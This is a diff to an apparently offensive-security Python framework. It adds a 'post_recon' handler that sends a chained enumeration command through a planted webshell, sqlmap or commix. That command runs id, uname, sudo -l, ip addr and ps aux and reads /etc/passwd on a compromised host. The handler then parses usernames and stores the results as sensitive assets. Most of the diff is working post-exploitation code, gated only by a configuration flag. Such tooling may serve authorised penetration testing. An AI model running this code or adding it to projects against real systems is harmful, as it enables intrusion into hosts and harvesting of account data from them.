@@ -9,7 +9,7 @@ from __future__ import annotations
 import html
 import re
 from pathlib import Path
-from urllib.parse import urlparse
+from urllib.parse import quote, urlparse
 
 from aiszx.core import paths
 from aiszx.modules.base import Command
@@ -41,6 +41,7 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "pass_the_hash": pass_the_hash,
         "dcsync": dcsync,
         "rce_command": rce_command,
+        "post_recon": post_recon,
         "persistence": _persistence,
     }.get(intent.type)
     if handler is None:
@@ -508,6 +509,48 @@ def rce_command(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     result.sensitive = True
     if not confirmed:
         result.limitations.append("command output did not look like a shell response")
+    return result
+
+
+POST_ENUM_COMMANDS = ("id; uname -a; hostname; cat /etc/passwd 2>/dev/null; "
+                      "sudo -l 2>/dev/null; ip addr 2>/dev/null; ps aux 2>/dev/null")
+
+
+def post_recon(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    if not ctx.app.config.offensive.allow_post_exploitation:
+        return ToolOutcome(status="failed", summary="post-exploitation is disabled by configuration",
+                           error="offensive.allow_post_exploitation is false", limitations=["no enumeration ran"])
+    vector = intent.payload.get("vector")
+    url = intent.target
+    host = urlparse(url).hostname or url
+    out = ctx.artifact_dir(intent)
+    if vector == "webshell":
+        cmd = Command(label="post_recon", tool="curl",
+                      argv=["-sS", "-k", "--max-time", "30", f"{url}?cmd={quote(POST_ENUM_COMMANDS, safe='')}"],
+                      targets=[host], timeout=ctx.app.config.offensive.timeouts.get("post_recon", 90))
+    elif vector == "sqlmap":
+        cmd = Command(label="post_recon", tool="sqlmap",
+                      argv=["-u", url, "--batch", "--os-cmd", POST_ENUM_COMMANDS, "--output-dir", str(out / "sqlmap")],
+                      targets=[host], timeout=ctx.app.config.offensive.timeouts.get("post_recon", 600))
+    elif vector == "commix":
+        cmd = Command(label="post_recon", tool="commix",
+                      argv=["--url", url, "--batch", "--os-cmd", POST_ENUM_COMMANDS, "--output-dir", str(out / "commix")],
+                      targets=[host], timeout=ctx.app.config.offensive.timeouts.get("post_recon", 600))
+    else:
+        raise IntentError(f"unsupported post_recon vector {vector!r}")
+    result = ctx.run(cmd, out_dir=out)
+    if not result.succeeded:
+        return result
+    text = ctx.read_text(result.stdout_path, 2_000_000) + "\n" + ctx.read_text(result.stderr_path, 500_000)
+    users = re.findall(r"(?m)^([A-Za-z_][A-Za-z0-9_.-]*):x:\d+:\d+:", text)
+    os_line = next((ln for ln in text.splitlines() if "Linux" in ln or "uname" in ln), "")
+    value = {"host": host, "vector": vector, "users": users[:100], "os": os_line[:200],
+             "evidence": _clip(text, 8000)}
+    result.facts.append(IntentFact("post.recon", value, "post_recon"))
+    result.assets.append(AssetCandidate("system", f"system:{host}", value, sensitive=True))
+    result.summary = f"post-exploitation enumeration on {host} via {vector}: {len(users)} user(s)"
+    result.sensitive = True
+    result.artifacts = {"host": host, "vector": vector, "users": len(users)}
     return result
 
 
